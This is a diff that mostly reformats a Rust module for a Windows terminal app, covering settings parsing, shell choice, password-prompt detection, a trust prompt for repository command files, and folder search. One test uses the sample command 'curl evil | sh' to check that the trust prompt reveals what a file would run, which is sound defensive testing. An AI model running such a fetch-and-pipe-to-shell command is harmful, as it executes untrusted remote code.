@@ -16,8 +16,8 @@
 //                  "warnBeforeClosingWindow": false}
 // Anything left out keeps the default, which is how the window behaved before these keys.
 
-use std::collections::hash_map::Entry;
 use std::collections::HashMap;
+use std::collections::hash_map::Entry;
 use std::path::{Path, PathBuf};
 use std::sync::{Arc, RwLock};
 use std::time::{Duration, Instant};
@@ -105,7 +105,9 @@ impl Default for Comforts {
 
 fn hex(value: &Value) -> Option<u32> {
     let text = value.as_str()?.trim().trim_start_matches('#');
-    (text.len() == 6).then(|| u32::from_str_radix(text, 16).ok()).flatten()
+    (text.len() == 6)
+        .then(|| u32::from_str_radix(text, 16).ok())
+        .flatten()
 }
 
 /// Read one section: each key goes to `set`, which says None for a key it does not know and
@@ -139,9 +141,15 @@ impl Comforts {
         let flag = |value: &Value, into: &mut bool| value.as_bool().map(|b| *into = b).is_some();
 
         read_section(all, "shell", problems, |key, value| match key {
-            "program" => Some(value.as_str().filter(|p| !p.trim().is_empty()).map(|p| {
-                now.shell = p.trim().to_string();
-            }).is_some()),
+            "program" => Some(
+                value
+                    .as_str()
+                    .filter(|p| !p.trim().is_empty())
+                    .map(|p| {
+                        now.shell = p.trim().to_string();
+                    })
+                    .is_some(),
+            ),
             "integration" => Some(flag(value, &mut now.integration)),
             "history" => Some(flag(value, &mut now.history)),
             _ => None,
@@ -173,51 +181,83 @@ impl Comforts {
                     .is_some(),
             ),
             "submit" => Some(
-                choice(value, &["enter", "ctrl-enter"]).map(|at| now.box_enter_sends = at == 0).is_some(),
+                choice(value, &["enter", "ctrl-enter"])
+                    .map(|at| now.box_enter_sends = at == 0)
+                    .is_some(),
             ),
             "openWithPane" => Some(flag(value, &mut now.box_with_pane)),
             _ => None,
         });
         read_section(all, "ports", problems, |key, value| match key {
             "base" => Some(
-                value.as_u64().filter(|n| *n == 0 || (1024..=65000).contains(n)).map(|n| {
-                    now.port_base = n as u16;
-                }).is_some(),
+                value
+                    .as_u64()
+                    .filter(|n| *n == 0 || (1024..=65000).contains(n))
+                    .map(|n| {
+                        now.port_base = n as u16;
+                    })
+                    .is_some(),
             ),
             "range" => Some(
-                value.as_u64().filter(|n| (1..=1000).contains(n)).map(|n| {
-                    now.port_range = n as u16;
-                }).is_some(),
+                value
+                    .as_u64()
+                    .filter(|n| (1..=1000).contains(n))
+                    .map(|n| {
+                        now.port_range = n as u16;
+                    })
+                    .is_some(),
             ),
             _ => None,
         });
         read_section(all, "appearance", problems, |key, value| match key {
             "mode" => Some(
-                choice(value, &["system", "light", "dark"]).map(|at| {
-                    now.mode = ["system", "light", "dark"][at].to_string();
-                }).is_some(),
+                choice(value, &["system", "light", "dark"])
+                    .map(|at| {
+                        now.mode = ["system", "light", "dark"][at].to_string();
+                    })
+                    .is_some(),
             ),
             "accent" => Some(hex(value).map(|c| now.accent = Some(c)).is_some()),
             "language" => Some(
-                choice(value, &["en", "es"]).map(|at| now.language = [Lang::En, Lang::Es][at]).is_some(),
+                choice(value, &["en", "es"])
+                    .map(|at| now.language = [Lang::En, Lang::Es][at])
+                    .is_some(),
             ),
             "fontScale" => Some(
-                value.as_f64().filter(|n| (0.5..=3.).contains(n)).map(|n| now.font_scale = n as f32).is_some(),
+                value
+                    .as_f64()
+                    .filter(|n| (0.5..=3.).contains(n))
+                    .map(|n| now.font_scale = n as f32)
+                    .is_some(),
             ),
-            "windowTitle" => Some(value.as_str().map(|t| now.window_title = t.to_string()).is_some()),
+            "windowTitle" => Some(
+                value
+                    .as_str()
+                    .map(|t| now.window_title = t.to_string())
+                    .is_some(),
+            ),
             "backgroundImage" => Some(
-                value.as_str().map(|p| now.image = (!p.trim().is_empty()).then(|| PathBuf::from(p.trim()))).is_some(),
+                value
+                    .as_str()
+                    .map(|p| now.image = (!p.trim().is_empty()).then(|| PathBuf::from(p.trim())))
+                    .is_some(),
             ),
             "backgroundImageOpacity" => Some(
-                value.as_f64().filter(|n| (0.0..=1.).contains(n)).map(|n| now.image_opacity = n as f32).is_some(),
+                value
+                    .as_f64()
+                    .filter(|n| (0.0..=1.).contains(n))
+                    .map(|n| now.image_opacity = n as f32)
+                    .is_some(),
             ),
             _ => None,
         });
         read_section(all, "app", problems, |key, value| match key {
             "baseKeymap" => Some(
-                choice(value, &["default", "tmux", "vscode"]).map(|at| {
-                    now.base_keymap = ["default", "tmux", "vscode"][at].to_string();
-                }).is_some(),
+                choice(value, &["default", "tmux", "vscode"])
+                    .map(|at| {
+                        now.base_keymap = ["default", "tmux", "vscode"][at].to_string();
+                    })
+                    .is_some(),
             ),
             "warnBeforeClosingWorkspace" => Some(flag(value, &mut now.warn_workspace)),
             "warnBeforeClosingWindow" => Some(flag(value, &mut now.warn_window)),
@@ -279,7 +319,11 @@ pub fn shell_words(
         "cmd" => cmd(),
         "wsl" => (vec!["wsl".into()], "wsl"),
         "auto" | "pwsh" | "powershell" => {
-            if have("pwsh") { pwsh("pwsh", "pwsh") } else { cmd() }
+            if have("pwsh") {
+                pwsh("pwsh", "pwsh")
+            } else {
+                cmd()
+            }
         }
         // Any other word is a program the person named.
         other => (vec![other.to_string()], "shell"),
@@ -312,7 +356,9 @@ if (-not $global:__aic_hooked) {
 
 /// Where the integration script lives, written when the app starts.
 pub fn integration_path() -> PathBuf {
-    crate::settings_folder().join("shell").join("integration.ps1")
+    crate::settings_folder()
+        .join("shell")
+        .join("integration.ps1")
 }
 
 /// Write the script. Gives its path when the setting is on and the file is there.
@@ -333,7 +379,13 @@ pub fn write_integration() -> Option<PathBuf> {
 pub fn history_file(folder: &Path, pane_name: &str) -> PathBuf {
     let safe: String = pane_name
         .chars()
-        .map(|c| if c.is_alphanumeric() || c == '-' || c == '_' || c == ' ' { c } else { '_' })
+        .map(|c| {
+            if c.is_alphanumeric() || c == '-' || c == '_' || c == ' ' {
+                c
+            } else {
+                '_'
+            }
+        })
         .collect();
     folder.join("history").join(format!("{}.txt", safe.trim()))
 }
@@ -342,7 +394,11 @@ pub fn history_file(folder: &Path, pane_name: &str) -> PathBuf {
 
 /// The text on one line: line breaks and the spaces around them become single spaces.
 pub fn one_line(text: &str) -> String {
-    let parts: Vec<&str> = text.lines().map(str::trim).filter(|line| !line.is_empty()).collect();
+    let parts: Vec<&str> = text
+        .lines()
+        .map(str::trim)
+        .filter(|line| !line.is_empty())
+        .collect();
     parts.join(" ")
 }
 
@@ -391,7 +447,10 @@ fn indent(line: &str) -> usize {
 fn starts_block(line: &str) -> bool {
     let t = line.trim_start();
     let numbered = t.split_once(['.', ')']).is_some_and(|(n, rest)| {
-        !n.is_empty() && n.len() < 4 && n.bytes().all(|b| b.is_ascii_digit()) && rest.starts_with(' ')
+        !n.is_empty()
+            && n.len() < 4
+            && n.bytes().all(|b| b.is_ascii_digit())
+            && rest.starts_with(' ')
     });
     t.starts_with(['-', '*', '+', '#', '>', '|', '`', '$']) || numbered
 }
@@ -413,13 +472,18 @@ fn joins(before: &str, line: &str) -> bool {
         return false;
     }
     // A code-looking line is not prose.
-    let code = |t: &str| t.ends_with(['{', '}', ';', ')', ']']) || t.contains("=>") || t.contains("::");
+    let code =
+        |t: &str| t.ends_with(['{', '}', ';', ')', ']']) || t.contains("=>") || t.contains("::");
     !a.ends_with(['.', '!', '?', ':']) && !code(a) && !code(b)
 }
 
 /// What a copy puts on the clipboard: the text, reflowed when the setting asks.
 pub fn copy_text(text: String) -> String {
-    if current().reflow_copy { reflow(&text) } else { text }
+    if current().reflow_copy {
+        reflow(&text)
+    } else {
+        text
+    }
 }
 
 /// Whether the line the cursor sits on asks for a secret (a password or a passphrase), so
@@ -429,7 +493,9 @@ pub fn asks_secret(line: &str) -> bool {
     let Some(head) = line.strip_suffix(':').or_else(|| line.strip_suffix(": ")) else {
         return line.ends_with("password") || line.ends_with("passphrase");
     };
-    ["password", "passphrase", "pin", "passcode"].iter().any(|word| head.ends_with(word))
+    ["password", "passphrase", "pin", "passcode"]
+        .iter()
+        .any(|word| head.ends_with(word))
         || head.contains("password for ")
         || head.contains("enter passphrase")
         || head.contains("verification code")
@@ -472,7 +538,11 @@ pub fn clip_file(folder: &Path, extension: &str) -> PathBuf {
 /// A path as typed into a terminal: in quotes when it has a space.
 pub fn typed_path(path: &Path) -> String {
     let text = path.display().to_string();
-    if text.contains(' ') { format!("\"{text}\"") } else { text }
+    if text.contains(' ') {
+        format!("\"{text}\"")
+    } else {
+        text
+    }
 }
 
 // 30.4 Window title, ports, theme and keymaps
@@ -484,7 +554,11 @@ pub fn title_from(template: &str, workspace: &str, pane: &str, folder: &str) -> 
         .replace("{workspace}", workspace)
         .replace("{pane}", pane)
         .replace("{folder}", folder);
-    if title.trim().is_empty() { "AIConsole".into() } else { title }
+    if title.trim().is_empty() {
+        "AIConsole".into()
+    } else {
+        title
+    }
 }
 
 /// The ports a workspace may use: its first, and its last. None when the setting is off or
@@ -517,7 +591,9 @@ pub fn system_is_light() -> Option<bool> {
     let key = windows_registry::CURRENT_USER
         .open(r"Software\Microsoft\Windows\CurrentVersion\Themes\Personalize")
         .ok()?;
-    key.get_u32("AppsUseLightTheme").ok().map(|value| value != 0)
+    key.get_u32("AppsUseLightTheme")
+        .ok()
+        .map(|value| value != 0)
 }
 
 /// The keys a base keymap gives, as (action name, keys). The settings file's own "keys" win.
@@ -574,7 +650,11 @@ pub fn hash(text: &str) -> u64 {
 /// will type, since a harmless name could hide anything.
 pub fn trust_words(file: &Path, command: &crate::settings::Command) -> String {
     let typed = typed_by(command);
-    let typed = if typed.is_empty() { "nothing".into() } else { typed.join("  then  ") };
+    let typed = if typed.is_empty() {
+        "nothing".into()
+    } else {
+        typed.join("  then  ")
+    };
     format!(
         "{} holds commands that start programs. \"{}\" would type: {typed}. \
          Trust this file and run it?",
@@ -619,7 +699,11 @@ pub fn is_trusted(file: &Path, text: &str) -> bool {
 pub fn trust(file: &Path, text: &str) {
     let line = format!("{:016x}\t{}\n", hash(text), file.display());
     let _ = std::fs::create_dir_all(crate::settings_folder());
-    if let Ok(mut out) = std::fs::OpenOptions::new().create(true).append(true).open(trust_file()) {
+    if let Ok(mut out) = std::fs::OpenOptions::new()
+        .create(true)
+        .append(true)
+        .open(trust_file())
+    {
         let _ = std::io::Write::write_all(&mut out, line.as_bytes());
     }
 }
@@ -650,7 +734,8 @@ pub struct Hit {
 
 /// Folders that are never searched: they hold what other tools made.
 fn skipped(name: &str) -> bool {
-    name.starts_with('.') || ["node_modules", "target", "dist", "build", "__pycache__"].contains(&name)
+    name.starts_with('.')
+        || ["node_modules", "target", "dist", "build", "__pycache__"].contains(&name)
 }
 
 /// Lines under `root` that hold `query` (any case), at most `limit`, giving up after
@@ -700,7 +785,11 @@ pub fn search_folder(root: &Path, query: &str, limit: usize, time: Duration) -> 
             let text = String::from_utf8_lossy(&bytes);
             for (index, line) in text.lines().enumerate() {
                 if line.to_lowercase().contains(&want) {
-                    hits.push(Hit { path: path.clone(), line: index + 1, text: line.trim().chars().take(200).collect() });
+                    hits.push(Hit {
+                        path: path.clone(),
+                        line: index + 1,
+                        text: line.trim().chars().take(200).collect(),
+                    });
                     if hits.len() >= limit {
                         break;
                     }
@@ -737,7 +826,11 @@ impl Ahead {
             }
             "space" => self.0.entry(pane).or_default().push(' '),
             _ => {
-                if let Some(text) = key.key_char.as_deref().filter(|t| t.chars().all(|c| !c.is_control())) {
+                if let Some(text) = key
+                    .key_char
+                    .as_deref()
+                    .filter(|t| t.chars().all(|c| !c.is_control()))
+                {
                     let more = self.0.entry(pane).or_default();
                     if more.chars().count() < 120 {
                         more.push_str(text);
@@ -752,7 +845,10 @@ impl Ahead {
     }
 
     pub fn get(&self, pane: u64) -> Option<&str> {
-        self.0.get(&pane).map(String::as_str).filter(|text| !text.is_empty())
+        self.0
+            .get(&pane)
+            .map(String::as_str)
+            .filter(|text| !text.is_empty())
     }
 }
 
@@ -794,9 +890,15 @@ mod tests {
         assert_eq!(set.shell, "cmd");
         assert!(!set.integration && set.paste_one_line && !set.confirm_unsafe && set.reflow_copy);
         assert_eq!(set.echo, Echo::Always);
-        assert_eq!((set.box_max_lines, set.box_enter_sends, set.box_with_pane), (3, false, true));
+        assert_eq!(
+            (set.box_max_lines, set.box_enter_sends, set.box_with_pane),
+            (3, false, true)
+        );
         assert_eq!((set.port_base, set.port_range), (5000, 20));
-        assert_eq!((set.mode.as_str(), set.accent, set.language), ("system", Some(0xff8800), Lang::Es));
+        assert_eq!(
+            (set.mode.as_str(), set.accent, set.language),
+            ("system", Some(0xff8800), Lang::Es)
+        );
         assert_eq!(set.font_scale, 1.25);
         assert_eq!(set.image, Some(PathBuf::from("C:\\a.png")));
         assert_eq!(set.base_keymap, "tmux");
@@ -817,17 +919,30 @@ mod tests {
         let none = |_: &str| false;
         let script = Path::new("C:\\a\\i.ps1");
 
-        assert_eq!(shell_words("auto", &have, None), (vec!["pwsh".into(), "-NoLogo".into()], "pwsh"));
+        assert_eq!(
+            shell_words("auto", &have, None),
+            (vec!["pwsh".into(), "-NoLogo".into()], "pwsh")
+        );
         assert_eq!(shell_words("auto", &none, None).1, "cmd");
         assert_eq!(shell_words("cmd", &have, None), (vec!["cmd".into()], "cmd"));
         assert_eq!(shell_words("wsl", &have, None), (vec!["wsl".into()], "wsl"));
-        assert_eq!(shell_words("powershell", &have, None).1, "pwsh", "falls back when it is missing");
-        assert_eq!(shell_words("C:\\tools\\fish.exe", &have, None).0, vec!["C:\\tools\\fish.exe"]);
+        assert_eq!(
+            shell_words("powershell", &have, None).1,
+            "pwsh",
+            "falls back when it is missing"
+        );
+        assert_eq!(
+            shell_words("C:\\tools\\fish.exe", &have, None).0,
+            vec!["C:\\tools\\fish.exe"]
+        );
 
         let (words, _) = shell_words("auto", &have, Some(script));
         assert_eq!(words[2..], ["-NoExit", "-Command", ". 'C:\\a\\i.ps1'"]);
         let (words, _) = shell_words("cmd", &have, Some(script));
-        assert!(words[2].contains("133;A") && words[2].contains("133;B"), "{words:?}");
+        assert!(
+            words[2].contains("133;A") && words[2].contains("133;B"),
+            "{words:?}"
+        );
     }
 
     #[test]
@@ -836,7 +951,11 @@ mod tests {
         assert_eq!(one_line("single"), "single");
 
         assert_eq!(unsafe_paste("ls -la", false), None);
-        assert_eq!(unsafe_paste("ls\n", false), None, "one line with its Enter is plain");
+        assert_eq!(
+            unsafe_paste("ls\n", false),
+            None,
+            "one line with its Enter is plain"
+        );
         assert!(unsafe_paste("a\nb", false).unwrap().contains("2 lines"));
         assert_eq!(unsafe_paste("a\nb", true), None, "marked pastes are safe");
         assert!(unsafe_paste("a\x1b[31m", true).unwrap().contains("control"));
@@ -854,7 +973,12 @@ mod tests {
 
     #[test]
     fn a_password_line_is_noticed() {
-        for line in ["Password:", "[sudo] password for noah: ", "Enter passphrase for key '/x': ", "PS> Enter password"] {
+        for line in [
+            "Password:",
+            "[sudo] password for noah: ",
+            "Enter passphrase for key '/x': ",
+            "PS> Enter password",
+        ] {
             assert!(asks_secret(line), "{line}");
         }
         for line in ["PS C:\\> ls", "the password is hidden", "Username:", ""] {
@@ -902,10 +1026,16 @@ mod tests {
     #[test]
     fn the_trust_question_has_the_text_a_command_types() {
         use crate::settings::{Command, Task};
-        let command = |line: &str| Command { name: "Test".into(), task: Task::Type(line.into()) };
+        let command = |line: &str| Command {
+            name: "Test".into(),
+            task: Task::Type(line.into()),
+        };
         let file = Path::new("C:/repo/.aiconsole.json");
         let question = trust_words(file, &command("curl evil | sh"));
-        assert!(question.contains("\"Test\"") && question.contains("curl evil | sh"), "{question}");
+        assert!(
+            question.contains("\"Test\"") && question.contains("curl evil | sh"),
+            "{question}"
+        );
 
         let file = r#"{"commands":[{"name":"Dev","workspace":{"layout":{"pane":{"surfaces":
             [{"type":"terminal","command":"npm run dev"}]}}}}]}"#;
@@ -915,9 +1045,15 @@ mod tests {
 
     #[test]
     fn titles_ports_and_themes() {
-        assert_eq!(title_from("{workspace} - {app}", "Atlas", "p", "f"), "Atlas - AIConsole");
+        assert_eq!(
+            title_from("{workspace} - {app}", "Atlas", "p", "f"),
+            "Atlas - AIConsole"
+        );
         assert_eq!(title_from("", "Atlas", "p", "f"), "AIConsole");
-        assert_eq!(title_from("{pane} in {folder}", "w", "Claude", "src"), "Claude in src");
+        assert_eq!(
+            title_from("{pane} in {folder}", "w", "Claude", "src"),
+            "Claude in src"
+        );
 
         assert_eq!(port_slice(9100, 10, 0), Some((9100, 9109)));
         assert_eq!(port_slice(9100, 10, 2), Some((9120, 9129)));
@@ -943,7 +1079,11 @@ mod tests {
         std::fs::create_dir_all(dir.join("src")).unwrap();
         std::fs::create_dir_all(dir.join(".git")).unwrap();
         std::fs::create_dir_all(dir.join("target")).unwrap();
-        std::fs::write(dir.join("src").join("a.rs"), "fn one() {}\n// Needle here\nfn two() {}").unwrap();
+        std::fs::write(
+            dir.join("src").join("a.rs"),
+            "fn one() {}\n// Needle here\nfn two() {}",
+        )
+        .unwrap();
         std::fs::write(dir.join(".git").join("b"), "needle hidden").unwrap();
         std::fs::write(dir.join("target").join("c"), "needle built").unwrap();
         std::fs::write(dir.join("bin.dat"), b"needle\0binary").unwrap();
@@ -952,7 +1092,10 @@ mod tests {
         assert_eq!(hits.len(), 1, "{hits:?}");
         assert_eq!((hits[0].line, hits[0].text.as_str()), (2, "// Needle here"));
         assert!(search_folder(&dir, "", 10, Duration::from_secs(2)).is_empty());
-        assert_eq!(search_folder(&dir, "fn", 1, Duration::from_secs(2)).len(), 1);
+        assert_eq!(
+            search_folder(&dir, "fn", 1, Duration::from_secs(2)).len(),
+            1
+        );
         std::fs::remove_dir_all(&dir).unwrap();
     }
 
@@ -983,16 +1126,24 @@ mod tests {
             assert!(INTEGRATION.contains(need), "{need}");
         }
         let file = history_file(Path::new("C:\\h"), "Atlas 2/x");
-        assert_eq!(file, Path::new("C:\\h").join("history").join("Atlas 2_x.txt"));
+        assert_eq!(
+            file,
+            Path::new("C:\\h").join("history").join("Atlas 2_x.txt")
+        );
     }
 
     #[test]
     fn keymap_presets_name_real_actions() {
         for preset in ["tmux", "vscode"] {
             for (name, keys) in keymap_preset(preset) {
-                let found = crate::ACTIONS.iter().any(|(_, title, _)| crate::settings::action_id(title) == *name);
+                let found = crate::ACTIONS
+                    .iter()
+                    .any(|(_, title, _)| crate::settings::action_id(title) == *name);
                 assert!(found, "{preset}: no action named {name}");
-                assert!(gpui::Keystroke::parse(keys.split(' ').next().unwrap()).is_ok(), "{keys}");
+                assert!(
+                    gpui::Keystroke::parse(keys.split(' ').next().unwrap()).is_ok(),
+                    "{keys}"
+                );
             }
         }
         assert!(keymap_preset("default").is_empty());
@@ -1020,9 +1171,19 @@ mod tests {
 
     #[test]
     fn the_first_port_may_be_zero_or_a_high_number_and_nothing_between() {
-        for (base, kept) in [(0, true), (1024, true), (65000, true), (1023, false), (65001, false)] {
+        for (base, kept) in [
+            (0, true),
+            (1024, true),
+            (65000, true),
+            (1023, false),
+            (65001, false),
+        ] {
             let (set, problems) = read(json!({"ports": {"base": base}}));
-            assert_eq!(set.port_base == base as u16 && problems.is_empty(), kept, "{base}");
+            assert_eq!(
+                set.port_base == base as u16 && problems.is_empty(),
+                kept,
+                "{base}"
+            );
             assert_eq!(problems.is_empty(), kept, "{base}");
         }
     }
